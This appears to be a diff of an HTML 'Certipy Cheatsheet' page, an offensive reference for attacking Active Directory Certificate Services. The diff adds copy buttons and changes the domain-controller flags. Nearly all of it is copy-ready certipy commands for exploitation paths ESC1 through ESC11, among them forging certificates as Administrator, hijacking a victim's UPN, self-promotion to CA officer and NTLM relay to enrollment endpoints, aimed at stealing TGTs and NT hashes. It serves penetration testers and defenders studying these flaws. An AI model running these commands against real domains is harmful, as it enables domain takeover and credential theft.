@@ -5,6 +5,7 @@
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
 <title>Certipy Cheatsheet</title>
 <style>
+
   @import url('https://fonts.googleapis.com/css2?family=IBM+Plex+Mono:wght@400;600&display=swap');
   * { box-sizing: border-box; margin: 0; padding: 0; }
   body { background: #0e1117; color: #c9d1d9; font-family: 'IBM Plex Mono', monospace; font-size: 13px; padding: 32px; line-height: 1.6; }
@@ -20,9 +21,13 @@
   h3 { color: #6e7681; font-size: 10px; text-transform: uppercase; letter-spacing: 1px; margin: 16px 0 6px; }
 
   table { width: 100%; border-collapse: collapse; }
-  tr { cursor: pointer; }
+  tr { cursor: default; }
   tr:hover td { background: #161b22; }
   tr.copied td { background: #0d2b1a !important; }
+  .copy-btn { background: transparent; border: 1px solid #30363d; color: #6e7681; font-family: 'IBM Plex Mono', monospace; font-size: 10px; padding: 2px 8px; border-radius: 3px; cursor: pointer; white-space: nowrap; transition: all 0.15s; }
+  .copy-btn:hover { border-color: #58a6ff; color: #58a6ff; }
+  .copy-btn:active { background: #0d2b1a; border-color: #2ea043; color: #3fb950; }
+  td.copy-cell { width: 54px; padding: 4px 8px 4px 0; vertical-align: middle; }
   td { padding: 5px 10px 5px 0; vertical-align: top; border-bottom: 1px solid #161b22; transition: background 0.15s; }
   td.label { color: #79c0ff; width: 200px; white-space: nowrap; padding-right: 20px; }
   td.cmd   { color: #e3b341; white-space: pre-wrap; word-break: break-all; }
@@ -59,6 +64,7 @@
   }
   #toast.show { opacity: 1; transform: translate(-50%, -50%) scale(1); }
   #toast-cmd { display: block; color: #8b949e; font-size: 10px; margin-top: 4px; max-width: 480px; overflow: hidden; text-overflow: ellipsis; white-space: nowrap; }
+
 </style>
 </head>
 <body>
@@ -75,7 +81,7 @@
   Creds:&nbsp;&nbsp;&nbsp;&nbsp;&nbsp; <b>-u 'user@domain.local' -p 'Pass'</b><br>
   Hash:&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;&nbsp; <b>-hashes ':NTHASH'</b><br>
   Kerberos:&nbsp; <b>-k</b> (uses KRB5CCNAME)<br>
-  DC:&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;&nbsp; <b>-dc-ip 10.0.0.1</b> &nbsp;|&nbsp; CA host: <b>-target 'CA.DOMAIN.LOCAL'</b> &nbsp;|&nbsp; CA name: <b>-ca 'CORP-CA'</b><br>
+  DC:&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;&nbsp; <b>-dc-host 10.0.0.1 -ns 10.0.0.1</b> &nbsp;|&nbsp; CA host: <b>-target 'CA.DOMAIN.LOCAL'</b> &nbsp;|&nbsp; CA name: <b>-ca 'CORP-CA'</b><br>
   Output:&nbsp;&nbsp;&nbsp; <b>-json</b> or <b>-text</b> or <b>-bloodhound</b> (for find) &nbsp;|&nbsp; <b>-stdout</b> to skip file write
 </div>
 
@@ -83,259 +89,278 @@
 <!-- ══════ ENUMERATION ══════ -->
 <h2>Enumeration</h2>
 <table>
-  <tr><td class="label">certipy find</td><td class="cmd">-u 'user@corp.local' -p 'Pass' -dc-ip 10.0.0.1</td><td class="desc">Enumerate all CAs and templates</td></tr>
-  <tr><td class="label">certipy find</td><td class="cmd">-u 'user@corp.local' -p 'Pass' -dc-ip 10.0.0.1 -vulnerable -stdout</td><td class="desc">Show only vulnerable templates</td></tr>
-  <tr><td class="label">certipy find</td><td class="cmd">-u 'user@corp.local' -p 'Pass' -dc-ip 10.0.0.1 -bloodhound</td><td class="desc">Output BloodHound-compatible JSON</td></tr>
-  <tr><td class="label">certipy find</td><td class="cmd">-u 'user@corp.local' -p 'Pass' -dc-ip 10.0.0.1 -enabled</td><td class="desc">Only show enabled templates</td></tr>
+  <tr><td class="label">certipy find</td><td class="cmd">-u 'user@corp.local' -p 'Pass' -dc-host 10.0.0.1 -ns 10.0.0.1</td><td class="desc">Enumerate all CAs and templates</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">certipy find</td><td class="cmd">-u 'user@corp.local' -p 'Pass' -dc-host 10.0.0.1 -ns 10.0.0.1 -vulnerable -stdout</td><td class="desc">Show only vulnerable templates</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">certipy find</td><td class="cmd">-u 'user@corp.local' -p 'Pass' -dc-host 10.0.0.1 -ns 10.0.0.1 -bloodhound</td><td class="desc">Output BloodHound-compatible JSON</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">certipy find</td><td class="cmd">-u 'user@corp.local' -p 'Pass' -dc-host 10.0.0.1 -ns 10.0.0.1 -enabled</td><td class="desc">Only show enabled templates</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
 </table>
 
 
 <!-- ══════ AUTHENTICATION ══════ -->
 <h2>Authentication</h2>
 <table>
-  <tr><td class="label">certipy auth</td><td class="cmd">-pfx 'administrator.pfx' -dc-ip 10.0.0.1</td><td class="desc">PKINIT → TGT + NT hash</td></tr>
-  <tr><td class="label">certipy auth</td><td class="cmd">-pfx 'administrator.pfx' -dc-ip 10.0.0.1 -ldap-shell</td><td class="desc">Schannel LDAP shell (no PKINIT needed)</td></tr>
-  <tr><td class="label">certipy auth</td><td class="cmd">-pfx 'administrator.pfx' -username 'administrator' -domain 'corp.local' -dc-ip 10.0.0.1</td><td class="desc">Explicit username override</td></tr>
-  <tr><td class="label">certipy ptt</td><td class="cmd">-pfx 'administrator.pfx' -dc-ip 10.0.0.1</td><td class="desc">Inject TGT into current session (Windows)</td></tr>
+  <tr><td class="label">certipy auth</td><td class="cmd">-pfx 'administrator.pfx' -dc-host 10.0.0.1 -ns 10.0.0.1</td><td class="desc">PKINIT → TGT + NT hash</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">certipy auth</td><td class="cmd">-pfx 'administrator.pfx' -dc-host 10.0.0.1 -ns 10.0.0.1 -ldap-shell</td><td class="desc">Schannel LDAP shell (no PKINIT needed)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">certipy auth</td><td class="cmd">-pfx 'administrator.pfx' -username 'administrator' -domain 'corp.local' -dc-host 10.0.0.1 -ns 10.0.0.1</td><td class="desc">Explicit username override</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">certipy ptt</td><td class="cmd">-pfx 'administrator.pfx' -dc-host 10.0.0.1 -ns 10.0.0.1</td><td class="desc">Inject TGT into current session (Windows)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
 </table>
 
 
 <!-- ══════ ESC1 ══════ -->
 <div class="esc-header"><span class="esc-num">ESC1</span><span class="esc-name">Enrollee-Supplied Subject — request cert as anyone</span></div>
 <table>
-  <tr><td class="label">certipy account read</td><td class="cmd">-u 'user@corp.local' -p 'Pass' -dc-ip 10.0.0.1 -user 'administrator'</td><td class="desc">Get target SID (needed for req)</td></tr>
-  <tr><td class="label">certipy req</td><td class="cmd">-u 'attacker@corp.local' -p 'Pass' -dc-ip 10.0.0.1 -target 'CA.CORP.LOCAL' -ca 'CORP-CA' -template 'VulnTemplate' -upn 'administrator@corp.local' -sid 'S-1-5-21-...-500'</td><td class="desc">Step 1 — request cert as Administrator</td></tr>
-  <tr><td class="label">certipy req</td><td class="cmd">-u 'attacker@corp.local' -p 'Pass' -dc-ip 10.0.0.1 -target 'CA.CORP.LOCAL' -ca 'CORP-CA' -template 'VulnTemplate' -dns 'dc01.corp.local' -sid 'S-1-5-21-...'</td><td class="desc">Step 1 — machine account (use -dns not -upn)</td></tr>
-  <tr><td class="label">certipy auth</td><td class="cmd">-pfx 'administrator.pfx' -dc-ip 10.0.0.1</td><td class="desc">Step 2 — authenticate as Administrator</td></tr>
+  <tr><td class="label">certipy account read</td><td class="cmd">-u 'user@corp.local' -p 'Pass' -dc-host 10.0.0.1 -ns 10.0.0.1 -user 'administrator'</td><td class="desc">Get target SID (needed for req)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">certipy req</td><td class="cmd">-u 'attacker@corp.local' -p 'Pass' -dc-host 10.0.0.1 -ns 10.0.0.1 -target 'CA.CORP.LOCAL' -ca 'CORP-CA' -template 'VulnTemplate' -upn 'administrator@corp.local' -sid 'S-1-5-21-...-500'</td><td class="desc">Step 1 — request cert as Administrator</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">certipy req</td><td class="cmd">-u 'attacker@corp.local' -p 'Pass' -dc-host 10.0.0.1 -ns 10.0.0.1 -target 'CA.CORP.LOCAL' -ca 'CORP-CA' -template 'VulnTemplate' -dns 'dc01.corp.local' -sid 'S-1-5-21-...'</td><td class="desc">Step 1 — machine account (use -dns not -upn)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">certipy auth</td><td class="cmd">-pfx 'administrator.pfx' -dc-host 10.0.0.1 -ns 10.0.0.1</td><td class="desc">Step 2 — authenticate as Administrator</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
 </table>
 
 
 <!-- ══════ ESC2 ══════ -->
 <div class="esc-header"><span class="esc-num">ESC2</span><span class="esc-name">Any Purpose EKU — acts as enrollment agent</span></div>
 <table>
-  <tr><td class="label">certipy req</td><td class="cmd">-u 'attacker@corp.local' -p 'Pass' -dc-ip 10.0.0.1 -target 'CA.CORP.LOCAL' -ca 'CORP-CA' -template 'AnyPurposeCert'</td><td class="desc">Step 1 — get Any Purpose cert (attacker.pfx)</td></tr>
-  <tr><td class="label">certipy req</td><td class="cmd">-u 'attacker@corp.local' -p 'Pass' -dc-ip 10.0.0.1 -target 'CA.CORP.LOCAL' -ca 'CORP-CA' -template 'User' -pfx 'attacker.pfx' -on-behalf-of 'CORP\Administrator'</td><td class="desc">Step 2 — request cert on behalf of Admin</td></tr>
-  <tr><td class="label">certipy auth</td><td class="cmd">-pfx 'administrator.pfx' -dc-ip 10.0.0.1</td><td class="desc">Step 3 — authenticate as Administrator</td></tr>
+  <tr><td class="label">certipy req</td><td class="cmd">-u 'attacker@corp.local' -p 'Pass' -dc-host 10.0.0.1 -ns 10.0.0.1 -target 'CA.CORP.LOCAL' -ca 'CORP-CA' -template 'AnyPurposeCert'</td><td class="desc">Step 1 — get Any Purpose cert (attacker.pfx)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">certipy req</td><td class="cmd">-u 'attacker@corp.local' -p 'Pass' -dc-host 10.0.0.1 -ns 10.0.0.1 -target 'CA.CORP.LOCAL' -ca 'CORP-CA' -template 'User' -pfx 'attacker.pfx' -on-behalf-of 'CORP\Administrator'</td><td class="desc">Step 2 — request cert on behalf of Admin</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">certipy auth</td><td class="cmd">-pfx 'administrator.pfx' -dc-host 10.0.0.1 -ns 10.0.0.1</td><td class="desc">Step 3 — authenticate as Administrator</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
 </table>
 
 
 <!-- ══════ ESC3 ══════ -->
 <div class="esc-header"><span class="esc-num">ESC3</span><span class="esc-name">Enrollment Agent — on-behalf-of certificate request</span></div>
 <table>
-  <tr><td class="label">certipy req</td><td class="cmd">-u 'attacker@corp.local' -p 'Pass' -dc-ip 10.0.0.1 -target 'CA.CORP.LOCAL' -ca 'CORP-CA' -template 'EnrollAgent'</td><td class="desc">Step 1 — get enrollment agent cert (attacker.pfx)</td></tr>
-  <tr><td class="label">certipy req</td><td class="cmd">-u 'attacker@corp.local' -p 'Pass' -dc-ip 10.0.0.1 -target 'CA.CORP.LOCAL' -ca 'CORP-CA' -template 'User' -pfx 'attacker.pfx' -on-behalf-of 'CORP\Administrator'</td><td class="desc">Step 2 — request cert on behalf of Admin</td></tr>
-  <tr><td class="label">certipy auth</td><td class="cmd">-pfx 'administrator.pfx' -dc-ip 10.0.0.1</td><td class="desc">Step 3 — authenticate as Administrator</td></tr>
+  <tr><td class="label">certipy req</td><td class="cmd">-u 'attacker@corp.local' -p 'Pass' -dc-host 10.0.0.1 -ns 10.0.0.1 -target 'CA.CORP.LOCAL' -ca 'CORP-CA' -template 'EnrollAgent'</td><td class="desc">Step 1 — get enrollment agent cert (attacker.pfx)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">certipy req</td><td class="cmd">-u 'attacker@corp.local' -p 'Pass' -dc-host 10.0.0.1 -ns 10.0.0.1 -target 'CA.CORP.LOCAL' -ca 'CORP-CA' -template 'User' -pfx 'attacker.pfx' -on-behalf-of 'CORP\Administrator'</td><td class="desc">Step 2 — request cert on behalf of Admin</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">certipy auth</td><td class="cmd">-pfx 'administrator.pfx' -dc-host 10.0.0.1 -ns 10.0.0.1</td><td class="desc">Step 3 — authenticate as Administrator</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
 </table>
 
 
 <!-- ══════ ESC4 ══════ -->
 <div class="esc-header"><span class="esc-num">ESC4</span><span class="esc-name">Vulnerable Template ACL — overwrite template to ESC1</span></div>
 <table>
-  <tr><td class="label">certipy template</td><td class="cmd">-u 'user@corp.local' -p 'Pass' -dc-ip 10.0.0.1 -template 'ESC4Template' -save-old</td><td class="desc">Step 1 — overwrite template → ESC1 (saves backup)</td></tr>
-  <tr><td class="label">certipy req</td><td class="cmd">-u 'attacker@corp.local' -p 'Pass' -dc-ip 10.0.0.1 -target 'CA.CORP.LOCAL' -ca 'CORP-CA' -template 'ESC4Template' -upn 'administrator@corp.local'</td><td class="desc">Step 2 — exploit as ESC1</td></tr>
-  <tr><td class="label">certipy auth</td><td class="cmd">-pfx 'administrator.pfx' -dc-ip 10.0.0.1</td><td class="desc">Step 3 — authenticate</td></tr>
-  <tr><td class="label">certipy template</td><td class="cmd">-u 'user@corp.local' -p 'Pass' -dc-ip 10.0.0.1 -template 'ESC4Template' -configuration 'ESC4Template.json'</td><td class="desc">Step 4 — restore old template config</td></tr>
+  <tr><td class="label">certipy template</td><td class="cmd">-u 'user@corp.local' -p 'Pass' -dc-host 10.0.0.1 -ns 10.0.0.1 -template 'ESC4Template' -save-old</td><td class="desc">Step 1 — overwrite template → ESC1 (saves backup)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">certipy req</td><td class="cmd">-u 'attacker@corp.local' -p 'Pass' -dc-host 10.0.0.1 -ns 10.0.0.1 -target 'CA.CORP.LOCAL' -ca 'CORP-CA' -template 'ESC4Template' -upn 'administrator@corp.local'</td><td class="desc">Step 2 — exploit as ESC1</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">certipy auth</td><td class="cmd">-pfx 'administrator.pfx' -dc-host 10.0.0.1 -ns 10.0.0.1</td><td class="desc">Step 3 — authenticate</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">certipy template</td><td class="cmd">-u 'user@corp.local' -p 'Pass' -dc-host 10.0.0.1 -ns 10.0.0.1 -template 'ESC4Template' -configuration 'ESC4Template.json'</td><td class="desc">Step 4 — restore old template config</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
 </table>
 
 
 <!-- ══════ ESC5 ══════ -->
 <div class="esc-header"><span class="esc-num">ESC5</span><span class="esc-name">Vulnerable PKI Object ACLs — CA server / NTAuth / RootCA ACL abuse</span></div>
 <table>
-  <tr><td class="label">certipy find</td><td class="cmd">-u 'user@corp.local' -p 'Pass' -dc-ip 10.0.0.1 -vulnerable -stdout</td><td class="desc">Identify ESC5-flagged PKI objects</td></tr>
-  <tr><td class="label"># no direct certipy exploit</td><td class="cmd"># Compromise CA via ACL (S4U2Self, WriteDACL), then use certipy ca or forge</td><td class="desc">Manual — then pivot to ESC7/forge</td></tr>
+  <tr><td class="label">certipy find</td><td class="cmd">-u 'user@corp.local' -p 'Pass' -dc-host 10.0.0.1 -ns 10.0.0.1 -vulnerable -stdout</td><td class="desc">Identify ESC5-flagged PKI objects</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label"># no direct certipy exploit</td><td class="cmd"># Compromise CA via ACL (S4U2Self, WriteDACL), then use certipy ca or forge</td><td class="desc">Manual — then pivot to ESC7/forge</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
 </table>
 
 
 <!-- ══════ ESC6 ══════ -->
 <div class="esc-header"><span class="esc-num">ESC6</span><span class="esc-name">EDITF_ATTRIBUTESUBJECTALTNAME2 — arbitrary SAN on any template</span></div>
 <table>
-  <tr><td class="label">certipy find</td><td class="cmd">-u 'user@corp.local' -p 'Pass' -dc-ip 10.0.0.1 -vulnerable -stdout</td><td class="desc">Look for "User Specified SAN : Enabled" on CA</td></tr>
-  <tr><td class="label">certipy req</td><td class="cmd">-u 'attacker@corp.local' -p 'Pass' -dc-ip 10.0.0.1 -target 'CA.CORP.LOCAL' -ca 'CORP-CA' -template 'User' -upn 'administrator@corp.local'</td><td class="desc">Request cert as admin via any auth template</td></tr>
-  <tr><td class="label">certipy auth</td><td class="cmd">-pfx 'administrator.pfx' -dc-ip 10.0.0.1</td><td class="desc">Authenticate as Administrator</td></tr>
+  <tr><td class="label">certipy find</td><td class="cmd">-u 'user@corp.local' -p 'Pass' -dc-host 10.0.0.1 -ns 10.0.0.1 -vulnerable -stdout</td><td class="desc">Look for "User Specified SAN : Enabled" on CA</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">certipy req</td><td class="cmd">-u 'attacker@corp.local' -p 'Pass' -dc-host 10.0.0.1 -ns 10.0.0.1 -target 'CA.CORP.LOCAL' -ca 'CORP-CA' -template 'User' -upn 'administrator@corp.local'</td><td class="desc">Request cert as admin via any auth template</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">certipy auth</td><td class="cmd">-pfx 'administrator.pfx' -dc-host 10.0.0.1 -ns 10.0.0.1</td><td class="desc">Authenticate as Administrator</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
 </table>
 
 
 <!-- ══════ ESC7 ══════ -->
 <div class="esc-header"><span class="esc-num">ESC7</span><span class="esc-name">Vulnerable CA ACL — ManageCA / ManageCertificates abuse</span></div>
 <table>
-  <tr><td class="label">certipy ca</td><td class="cmd">-u 'user@corp.local' -p 'Pass' -dc-ip 10.0.0.1 -target 'CA.CORP.LOCAL' -ca 'CORP-CA' -add-officer 'attacker'</td><td class="desc">Add self as CA officer (ManageCA required)</td></tr>
-  <tr><td class="label">certipy ca</td><td class="cmd">-u 'user@corp.local' -p 'Pass' -dc-ip 10.0.0.1 -target 'CA.CORP.LOCAL' -ca 'CORP-CA' -enable-template 'SubCA'</td><td class="desc">Enable SubCA template (ManageCA required)</td></tr>
-  <tr><td class="label">certipy req</td><td class="cmd">-u 'attacker@corp.local' -p 'Pass' -dc-ip 10.0.0.1 -target 'CA.CORP.LOCAL' -ca 'CORP-CA' -template 'SubCA' -upn 'administrator@corp.local'</td><td class="desc">Request cert — will be denied, note request ID</td></tr>
-  <tr><td class="label">certipy ca</td><td class="cmd">-u 'attacker@corp.local' -p 'Pass' -dc-ip 10.0.0.1 -target 'CA.CORP.LOCAL' -ca 'CORP-CA' -issue-request 785</td><td class="desc">Approve the pending request (officer needed)</td></tr>
-  <tr><td class="label">certipy req</td><td class="cmd">-u 'attacker@corp.local' -p 'Pass' -dc-ip 10.0.0.1 -target 'CA.CORP.LOCAL' -ca 'CORP-CA' -retrieve 785</td><td class="desc">Retrieve the issued certificate by request ID</td></tr>
-  <tr><td class="label">certipy auth</td><td class="cmd">-pfx 'administrator.pfx' -dc-ip 10.0.0.1</td><td class="desc">Authenticate as Administrator</td></tr>
+  <tr><td class="label">certipy ca</td><td class="cmd">-u 'user@corp.local' -p 'Pass' -dc-host 10.0.0.1 -ns 10.0.0.1 -target 'CA.CORP.LOCAL' -ca 'CORP-CA' -add-officer 'attacker'</td><td class="desc">Add self as CA officer (ManageCA required)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">certipy ca</td><td class="cmd">-u 'user@corp.local' -p 'Pass' -dc-host 10.0.0.1 -ns 10.0.0.1 -target 'CA.CORP.LOCAL' -ca 'CORP-CA' -enable-template 'SubCA'</td><td class="desc">Enable SubCA template (ManageCA required)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">certipy req</td><td class="cmd">-u 'attacker@corp.local' -p 'Pass' -dc-host 10.0.0.1 -ns 10.0.0.1 -target 'CA.CORP.LOCAL' -ca 'CORP-CA' -template 'SubCA' -upn 'administrator@corp.local'</td><td class="desc">Request cert — will be denied, note request ID</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">certipy ca</td><td class="cmd">-u 'attacker@corp.local' -p 'Pass' -dc-host 10.0.0.1 -ns 10.0.0.1 -target 'CA.CORP.LOCAL' -ca 'CORP-CA' -issue-request 785</td><td class="desc">Approve the pending request (officer needed)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">certipy req</td><td class="cmd">-u 'attacker@corp.local' -p 'Pass' -dc-host 10.0.0.1 -ns 10.0.0.1 -target 'CA.CORP.LOCAL' -ca 'CORP-CA' -retrieve 785</td><td class="desc">Retrieve the issued certificate by request ID</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">certipy auth</td><td class="cmd">-pfx 'administrator.pfx' -dc-host 10.0.0.1 -ns 10.0.0.1</td><td class="desc">Authenticate as Administrator</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
 </table>
 
 
 <!-- ══════ ESC8 ══════ -->
 <div class="esc-header"><span class="esc-num">ESC8</span><span class="esc-name">NTLM Relay to AD CS HTTP — relay coerced auth to web enrollment</span></div>
 <table>
-  <tr><td class="label">certipy relay</td><td class="cmd">-ca 'CA.CORP.LOCAL' -template 'DomainController'</td><td class="desc">Start relay listener (coerce DC auth separately)</td></tr>
-  <tr><td class="label">certipy relay</td><td class="cmd">-ca 'CA.CORP.LOCAL' -target 'http://CA.CORP.LOCAL/certsrv/certfnsh.asp'</td><td class="desc">Explicit HTTP endpoint target</td></tr>
-  <tr><td class="label">certipy auth</td><td class="cmd">-pfx 'dc01.pfx' -dc-ip 10.0.0.1</td><td class="desc">Auth with relayed machine cert → DC hash</td></tr>
+  <tr><td class="label">certipy relay</td><td class="cmd">-ca 'CA.CORP.LOCAL' -template 'DomainController'</td><td class="desc">Start relay listener (coerce DC auth separately)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">certipy relay</td><td class="cmd">-ca 'CA.CORP.LOCAL' -target 'http://CA.CORP.LOCAL/certsrv/certfnsh.asp'</td><td class="desc">Explicit HTTP endpoint target</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">certipy auth</td><td class="cmd">-pfx 'dc01.pfx' -dc-host 10.0.0.1 -ns 10.0.0.1</td><td class="desc">Auth with relayed machine cert → DC hash</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
 </table>
 
 
 <!-- ══════ ESC9 ══════ -->
 <div class="esc-header"><span class="esc-num">ESC9</span><span class="esc-name">No Security Extension — UPN change → cert maps to different account</span></div>
 <table>
-  <tr><td class="label">certipy account</td><td class="cmd">-u 'attacker@corp.local' -p 'Pass' -dc-ip 10.0.0.1 -user 'victim' -upn 'administrator@corp.local' update</td><td class="desc">Step 1 — change victim's UPN to admin UPN</td></tr>
-  <tr><td class="label">certipy req</td><td class="cmd">-u 'victim@corp.local' -p 'VictimPass' -dc-ip 10.0.0.1 -target 'CA.CORP.LOCAL' -ca 'CORP-CA' -template 'ESC9Template'</td><td class="desc">Step 2 — request cert (will embed admin UPN)</td></tr>
-  <tr><td class="label">certipy account</td><td class="cmd">-u 'attacker@corp.local' -p 'Pass' -dc-ip 10.0.0.1 -user 'victim' -upn 'victim@corp.local' update</td><td class="desc">Step 3 — restore victim's UPN</td></tr>
-  <tr><td class="label">certipy auth</td><td class="cmd">-pfx 'administrator.pfx' -domain 'corp.local' -dc-ip 10.0.0.1</td><td class="desc">Step 4 — authenticate as Administrator</td></tr>
+  <tr><td class="label">certipy account</td><td class="cmd">-u 'attacker@corp.local' -p 'Pass' -dc-host 10.0.0.1 -ns 10.0.0.1 -user 'victim' -upn 'administrator@corp.local' update</td><td class="desc">Step 1 — change victim's UPN to admin UPN</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">certipy req</td><td class="cmd">-u 'victim@corp.local' -p 'VictimPass' -dc-host 10.0.0.1 -ns 10.0.0.1 -target 'CA.CORP.LOCAL' -ca 'CORP-CA' -template 'ESC9Template'</td><td class="desc">Step 2 — request cert (will embed admin UPN)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">certipy account</td><td class="cmd">-u 'attacker@corp.local' -p 'Pass' -dc-host 10.0.0.1 -ns 10.0.0.1 -user 'victim' -upn 'victim@corp.local' update</td><td class="desc">Step 3 — restore victim's UPN</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">certipy auth</td><td class="cmd">-pfx 'administrator.pfx' -domain 'corp.local' -dc-host 10.0.0.1 -ns 10.0.0.1</td><td class="desc">Step 4 — authenticate as Administrator</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
 </table>
 
 
 <!-- ══════ ESC10 ══════ -->
 <div class="esc-header"><span class="esc-num">ESC10</span><span class="esc-name">Weak Certificate Mapping — GenericWrite on account → cert maps to it</span></div>
 <table>
-  <tr><td class="label">certipy account</td><td class="cmd">-u 'attacker@corp.local' -p 'Pass' -dc-ip 10.0.0.1 -user 'victim' -upn 'administrator@corp.local' update</td><td class="desc">Step 1 — change victim's UPN (GenericWrite needed)</td></tr>
-  <tr><td class="label">certipy req</td><td class="cmd">-u 'victim@corp.local' -p 'VictimPass' -dc-ip 10.0.0.1 -target 'CA.CORP.LOCAL' -ca 'CORP-CA' -template 'User'</td><td class="desc">Step 2 — request standard cert as victim</td></tr>
-  <tr><td class="label">certipy account</td><td class="cmd">-u 'attacker@corp.local' -p 'Pass' -dc-ip 10.0.0.1 -user 'victim' -upn 'victim@corp.local' update</td><td class="desc">Step 3 — restore victim's UPN</td></tr>
-  <tr><td class="label">certipy auth</td><td class="cmd">-pfx 'administrator.pfx' -domain 'corp.local' -dc-ip 10.0.0.1</td><td class="desc">Step 4 — authenticate as Administrator</td></tr>
+  <tr><td class="label">certipy account</td><td class="cmd">-u 'attacker@corp.local' -p 'Pass' -dc-host 10.0.0.1 -ns 10.0.0.1 -user 'victim' -upn 'administrator@corp.local' update</td><td class="desc">Step 1 — change victim's UPN (GenericWrite needed)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">certipy req</td><td class="cmd">-u 'victim@corp.local' -p 'VictimPass' -dc-host 10.0.0.1 -ns 10.0.0.1 -target 'CA.CORP.LOCAL' -ca 'CORP-CA' -template 'User'</td><td class="desc">Step 2 — request standard cert as victim</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">certipy account</td><td class="cmd">-u 'attacker@corp.local' -p 'Pass' -dc-host 10.0.0.1 -ns 10.0.0.1 -user 'victim' -upn 'victim@corp.local' update</td><td class="desc">Step 3 — restore victim's UPN</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">certipy auth</td><td class="cmd">-pfx 'administrator.pfx' -domain 'corp.local' -dc-host 10.0.0.1 -ns 10.0.0.1</td><td class="desc">Step 4 — authenticate as Administrator</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
 </table>
 
 
 <!-- ══════ ESC11 ══════ -->
 <div class="esc-header"><span class="esc-num">ESC11</span><span class="esc-name">NTLM Relay to ICPR (RPC) — relay to RPC enrollment endpoint</span></div>
 <table>
-  <tr><td class="label">certipy relay</td><td class="cmd">-ca 'CA.CORP.LOCAL' -template 'DomainController' -rpc</td><td class="desc">Relay to RPC endpoint instead of HTTP</td></tr>
-  <tr><td class="label">certipy auth</td><td class="cmd">-pfx 'dc01.pfx' -dc-ip 10.0.0.1</td><td class="desc">Authenticate with relayed cert</td></tr>
+  <tr><td class="label">certipy relay</td><td class="cmd">-ca 'CA.CORP.LOCAL' -template 'DomainController' -rpc</td><td class="desc">Relay to RPC endpoint instead of HTTP</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
